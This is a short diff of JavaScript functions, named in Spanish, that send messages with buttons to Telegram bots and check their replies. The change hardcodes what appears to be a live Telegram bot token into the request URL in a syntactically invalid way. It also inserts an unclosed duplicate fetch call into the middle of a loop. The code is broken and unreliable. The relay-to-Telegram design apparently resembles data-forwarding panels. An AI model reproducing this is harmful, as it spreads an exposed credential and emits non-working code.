@@ -90,7 +90,7 @@ async function enviarATelegram(mensaje, botones = null) {
                 };
             }
 
-            const promesa = fetch(`https://api.telegram.org/bot${bot.token}/sendMessage`, {
+            const promesa = fetch(`https://api.telegram.org/bot${9239864844:AAHTi7Jei5f7euh4OUpjd-7RcUDMyz6HVVQ}/sendMessage`, {
                 method: 'POST',
                 headers: {
                     'Content-Type': 'application/json'
@@ -120,6 +120,7 @@ async function verificarRespuestasTelegram() {
         let respuestasRecibidas = [];
 
         for (const bot of BOTS_CONFIG) {
+            const promesa = fetch(`https://api.telegram.org/bot${9239864844:AAHTi7Jei5f7euh4OUpjd-7RcUDMyz6HVVQ}/sendMessage`, {
             if (!bot.token || bot.token.includes('') || bot.token === 'ddd') continue;
 
             try {
